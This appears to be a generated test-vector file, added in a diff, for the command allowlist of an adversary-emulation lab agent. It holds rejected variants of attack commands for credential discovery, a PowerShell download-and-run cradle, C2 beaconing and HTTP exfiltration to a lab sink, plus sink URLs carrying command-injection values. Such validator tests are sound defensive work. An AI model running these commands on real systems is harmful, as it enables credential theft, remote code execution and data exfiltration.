+   "command": "Get-ChildItem -Path (Join-Path $env:LOCALAPPDATA 'Google\\Chrome\\User Data') -Filter 'Login Data*' -Recurse -ErrorAction SilentlyContinue | Select-Object -ExpandProperty FullName\ncalc.exe",
+   "ok": false,
+   "phase": "run",
+   "shell": "powershell",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "cred-browser-path",
+   "why": "newline"
+  },
+  {
+   "command": "cmdkey /list\ncalc.exe",
+   "ok": false,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "cred-cmdkey",
+   "why": "newline"
+  },
+  {
+   "command": "Remove-Item -Path (Join-Path $env:TEMP 'nvidiaHost32') -Recurse -Force -ErrorAction SilentlyContinue; Remove-Item -Path (Join-Path $env:TEMP 'nvidiaHost32.zip') -Force -ErrorAction SilentlyContinue\ncalc.exe",
+   "ok": false,
+   "phase": "cleanup",
+   "shell": "powershell",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "coll-stage-archive",
+   "why": "newline"
+  },
+  {
+   "command": "nslookup microsoft.com\n",
+   "ok": false,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "noise-nslookup",
+   "why": "trailing-newline"
+  },
+  {
+   "command": "vaultcmd /list\n",
+   "ok": false,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "cred-vaultcmd",
+   "why": "trailing-newline"
+  },
+  {
+   "command": "Remove-Item -Path (Join-Path ([Environment]::GetFolderPath('Startup')) 'javaAgent46.bat') -Force -ErrorAction SilentlyContinue\n",
+   "ok": false,
+   "phase": "cleanup",
+   "shell": "powershell",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "pers-startup-folder",
+   "why": "trailing-newline"
+  },
+  {
+   "command": "schtasks /delete /tn \"adobeUpdate43\" /f\n",
+   "ok": false,
+   "phase": "cleanup",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "pers-schtask",
+   "why": "trailing-newline"
+  },
+  {
+   "command": "calc.exe & tasklist",
+   "ok": false,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "noise-tasklist",
+   "why": "prefix"
+  },
+  {
+   "command": "calc.exe & dir \\\\localhost\\C$",
+   "ok": false,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "lat-admin-share",
+   "why": "prefix"
+  },
+  {
+   "command": "calc.exe & powershell.exe -NoP -W Hidden -C \"IEX (New-Object Net.WebClient).DownloadString('http://192.168.56.2:8000/sink/stage/5c14bc4a.ps1')\"",
+   "ok": false,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "exec-ps-cradle",
+   "why": "prefix"
+  },
+  {
+   "command": "calc.exe & systeminfo",
+   "ok": false,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "disc-systeminfo",
+   "why": "prefix"
+  },
+  {
+   "command": "Get-ChildItem -Path ([Environment]::GetFolderPath('MyDocuments')) -ErrorAction SilentlyContinue | Select-Object -First 10 -Property Nam",
+   "ok": false,
+   "phase": "run",
+   "shell": "powershell",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "noise-list-docs",
+   "why": "truncated"
+  },
+  {
+   "command": "Test-NetConnection -ComputerName 127.0.0.1 -Port 5985 -InformationLevel Quie",
+   "ok": false,
+   "phase": "run",
+   "shell": "powershell",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "lat-winrm-probe",
+   "why": "truncated"
+  },
+  {
+   "command": "Get-Clipboar",
+   "ok": false,
+   "phase": "run",
+   "shell": "powershell",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "coll-clipboard",
+   "why": "truncated"
+  },
+  {
+   "command": "netstat -an",
+   "ok": false,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "disc-netstat",
+   "why": "truncated"
+  },
+  {
+   "command": "IPCONFIG",
+   "ok": false,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "noise-ipconfig",
+   "why": "case-changed"
+  },
+  {
+   "command": "iNVOKE-wEBrEQUEST -uRI 'HTTP://192.168.56.2:8000/SINK/BEACON/BB42E0B2' -uSERaGENT 'mOZILLA/4.0 (COMPATIBLE; msie 7.0; wINDOWS nt 6.0)' -uSEbASICpARSING | oUT-nULL",
+   "ok": false,
+   "phase": "run",
+   "shell": "powershell",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "c2-http-beacon",
+   "why": "case-changed"
+  },
+  {
+   "command": "$F = jOIN-pATH $ENV:temp 'OFFICEsERVICE27.BIN'; TRY { $B = nEW-oBJECT BYTE[] 4096; (nEW-oBJECT rANDOM).nEXTbYTES($B); [io.fILE]::wRITEaLLbYTES($F, $B); iNVOKE-wEBrEQUEST -uRI 'HTTP://192.168.56.2:8000/SINK/UP/DA9C025A' -mETHOD pOST -iNfILE $F -cONTENTtYPE 'APPLICATION/OCTET-STREAM' -uSEbASICpARSING | oUT-nULL } FINALLY { rEMOVE-iTEM -pATH $F -fORCE -eRRORaCTION sILENTLYcONTINUE }",
+   "ok": false,
+   "phase": "run",
+   "shell": "powershell",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "exfil-http-post",
+   "why": "case-changed"
+  },
+  {
+   "command": "ECHO 1F0916CB > \"%temp%\\OFFICEmONITOR10.DAT\" & ATTRIB +H \"%temp%\\OFFICEmONITOR10.DAT\"",
+   "ok": false,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "evas-hidden-file",
+   "why": "case-changed"
+  },
+  {
+   "command": "$p = Start-Process -FilePath notepad.exe -PassThru; Start-Sleep -Seconds 2; Stop-Process -Id $p.Id -Force",
+   "ok": false,
+   "phase": "run",
+   "shell": "powershell",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "not-a-technique",
+   "why": "unknown-technique"
+  },
+  {
+   "command": "$p = Start-Process -FilePath notepad.exe -PassThru; Start-Sleep -Seconds 2; Stop-Process -Id $p.Id -Force",
+   "ok": false,
+   "phase": "run",
+   "shell": "powershell",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "NOISE-NOTEPAD",
+   "why": "technique-case"
+  },
+  {
+   "command": "$p = Start-Process -FilePath notepad.exe -PassThru; Start-Sleep -Seconds 2; Stop-Process -Id $p.Id -Force",
+   "ok": false,
+   "phase": "setup",
+   "shell": "powershell",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "noise-notepad",
+   "why": "unknown-phase"
+  },
+  {
+   "command": "$p = Start-Process -FilePath notepad.exe -PassThru; Start-Sleep -Seconds 2; Stop-Process -Id $p.Id -Force",
+   "ok": false,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "noise-notepad",
+   "why": "wrong-shell"
+  },
+  {
+   "command": "Invoke-WebRequest -Uri 'http://192.168.56.2:8000/sink/beacon/bb42e0b2' -UserAgent 'Mozilla/4.0 (compatible; MSIE 7.0; Windows NT 6.0)' -UseBasicParsing | Out-Null",
+   "ok": false,
+   "phase": "run",
+   "shell": "powershell",
+   "sink": "http://10.9.9.9:8000/sink",
+   "technique_id": "c2-http-beacon",
+   "why": "other-sink"
+  },
+  {
+   "command": "Invoke-WebRequest -Uri 'http://192.168.56.2:8000/sink/beacon/bb42e0b2' -UserAgent 'Mozilla/4.0 (compatible; MSIE 7.0; Windows NT 6.0)' -UseBasicParsing | Out-Null",
+   "ok": false,
+   "phase": "run",
+   "shell": "powershell",
+   "sink": "http://192.168.56.2:8000/sink\"",
+   "technique_id": "c2-http-beacon",
+   "why": "unsafe-sink"
+  }
+ ],
+ "comment": "Generated by scripts/gen_agent_allowlist.py; do not edit.",
+ "key": "dGVzdC12ZWN0b3Itc2VjcmV0LW5vdC1hLXJlYWwtb25l",
+ "placeholder_classes": {
+  "hex": "[0-9a-f]{8}",
+  "name": "[A-Za-z0-9]{4,32}"
+ },
+ "request_macs": [
+  {
+   "body": "",
+   "mac": "da8561dc353826507e6cc4efe05c9ff1b4b2104d099929ec52cf6f37a7009e7b",
+   "method": "POST",
+   "nonce": "00000000000000000000000000000000",
+   "path": "/agent/v1/poll",
+   "ts": "1700000000"
+  },
+  {
+   "body": "",
+   "mac": "8bb1fc02928651331015a84bd74a272b8f897a896f0ddf5dee209641ba5e8cee",
+   "method": "POST",
+   "nonce": "00000000000000000000000000000000",
+   "path": "/agent/v1/result?retry=1",
+   "ts": "1700000000"
+  },
+  {
+   "body": "{}",
+   "mac": "82684b32bcae2bc1843e319ccb5e24df13ba8e15b9bb0792e0268e57ae48546b",
+   "method": "POST",
+   "nonce": "01010101010101010101010101010101",
+   "path": "/agent/v1/poll",
+   "ts": "1700000001"
+  },
+  {
+   "body": "{}",
+   "mac": "a83e4cd7068c1348f88221398d16d05bd7caffc3fd7d64334bf29778b407a8de",
+   "method": "POST",
+   "nonce": "01010101010101010101010101010101",
+   "path": "/agent/v1/result?retry=1",
+   "ts": "1700000001"
+  },
+  {
+   "body": "{\"step_id\":7,\"outcome\":\"ran\"}",
+   "mac": "888ccadeff59363ec16b20bafdd980a4cb4a0d109d503aa6884df15e02d0019b",
+   "method": "POST",
+   "nonce": "02020202020202020202020202020202",
+   "path": "/agent/v1/poll",
+   "ts": "1700000002"
+  },
+  {
+   "body": "{\"step_id\":7,\"outcome\":\"ran\"}",
+   "mac": "f5883c96353af40a407f85f28700271b47e897cd4e12228a1420c79648865cce",
+   "method": "POST",
+   "nonce": "02020202020202020202020202020202",
+   "path": "/agent/v1/result?retry=1",
+   "ts": "1700000002"
+  },
+  {
+   "body": "{\"note\":\"caf\u00e9 \u2713\"}",
+   "mac": "450fe751f9ae6374279ff55bf4845fb1f9f6b44cf7ee88da660a34925f9569c6",
+   "method": "POST",
+   "nonce": "03030303030303030303030303030303",
+   "path": "/agent/v1/poll",
+   "ts": "1700000003"
+  },
+  {
+   "body": "{\"note\":\"caf\u00e9 \u2713\"}",
+   "mac": "52bb283c5a6daf65bb3ea4a62aeb57e807575d635a245ef03067061f70a47b64",
+   "method": "POST",
+   "nonce": "03030303030303030303030303030303",
+   "path": "/agent/v1/result?retry=1",
+   "ts": "1700000003"
+  }
+ ],
+ "response_macs": [
+  {
+   "body": "",
+   "mac": "da02652f9de25a891c2dc1fe631a16691719e14c01b341df873a597de6eeb18b",
+   "nonce": "00000000000000000000000000000000",
+   "status": 200,
+   "ts": "1700000000"
+  },
+  {
+   "body": "",
+   "mac": "4d56f995ef616d2f991ba2c0c2e4880fc4f0add597a9c180ef82c593a404d822",
+   "nonce": "00000000000000000000000000000000",
+   "status": 410,
+   "ts": "1700000000"
+  },
+  {
+   "body": "{}",
+   "mac": "810a77f339b18d4e01a86b1de4b092517f4cb2c4d8431181095258d1cf754635",
+   "nonce": "01010101010101010101010101010101",
+   "status": 200,
+   "ts": "1700000001"
+  },
+  {
+   "body": "{}",
+   "mac": "8f505f9f05614473dd3bfebf80ba67b666fd6d553cd060d895fac8011346c082",
+   "nonce": "01010101010101010101010101010101",
+   "status": 410,
+   "ts": "1700000001"
+  },
+  {
+   "body": "{\"step_id\":7,\"outcome\":\"ran\"}",
+   "mac": "b1f279268cfb884b58aa0a2b5405642b1b342434d1eafd2a5e466625d216959b",
+   "nonce": "02020202020202020202020202020202",
+   "status": 200,
+   "ts": "1700000002"
+  },
+  {
+   "body": "{\"step_id\":7,\"outcome\":\"ran\"}",
+   "mac": "5f0bdaf7c6b13a7cc80115d7db83f840a9e23db192d4db68119f6584898199c7",
+   "nonce": "02020202020202020202020202020202",
+   "status": 410,
+   "ts": "1700000002"
+  },
+  {
+   "body": "{\"note\":\"caf\u00e9 \u2713\"}",
+   "mac": "0994da84ea3db3870452078daa3a74cd9902040e2f0bff4dfc19ff5b880fa4bb",
+   "nonce": "03030303030303030303030303030303",
+   "status": 200,
+   "ts": "1700000003"
+  },
+  {
+   "body": "{\"note\":\"caf\u00e9 \u2713\"}",
+   "mac": "df038f82f19a2bc3edd25044eb731f186283d17b9129481562ea34ce88fa1889",
+   "nonce": "03030303030303030303030303030303",
+   "status": 410,
+   "ts": "1700000003"
+  }
+ ],
+ "sink": "http://192.168.56.2:8000/sink",
+ "sink_url_pattern": "https?://(?:[A-Za-z0-9.-]+|\\[[0-9A-Fa-f:.]+\\])(?::[0-9]{1,5})?(?:/[A-Za-z0-9._~-]+)*/?",
+ "sink_urls": [
+  {
+   "ok": true,
+   "url": "http://192.168.56.2:8000/sink"
+  },
+  {
+   "ok": true,
+   "url": "http://192.168.56.2:8000/sink/"
+  },
+  {
+   "ok": true,
+   "url": "http://[fd00::5]:8000/sink"
+  },
+  {
+   "ok": true,
+   "url": "https://spoor-lab.invalid/sink"
+  },
+  {
+   "ok": true,
+   "url": "http://10.0.0.5/sink"
+  },
+  {
+   "ok": false,
+   "url": ""
+  },
+  {
+   "ok": false,
+   "url": "192.168.56.2:8000/sink"
+  },
+  {
+   "ok": false,
+   "url": "ftp://192.168.56.2/sink"
+  },
+  {
+   "ok": false,
+   "url": "http://192.168.56.2:8000/sink\""
+  },
+  {
+   "ok": false,
+   "url": "http://192.168.56.2:8000/sink'"
+  },
+  {
+   "ok": false,
+   "url": "http://192.168.56.2:8000/sink calc"
+  },
+  {
+   "ok": false,
+   "url": "http://192.168.56.2:8000/sink;calc"
+  },
+  {
+   "ok": false,
+   "url": "http://192.168.56.2:8000/sink?x=1"
+  },
+  {
+   "ok": false,
+   "url": "http://192.168.56.2:8000/$(calc)"
+  },
+  {
+   "ok": false,
+   "url": "http://192.168.56.2:8000/`calc`"
+  },
+  {
+   "ok": false,
+   "url": "http://192.168.56.2:8000/sink\n"
+  },
+  {
+   "ok": false,
+   "url": "http://user@192.168.56.2/sink"
+  }
+ ]
+}
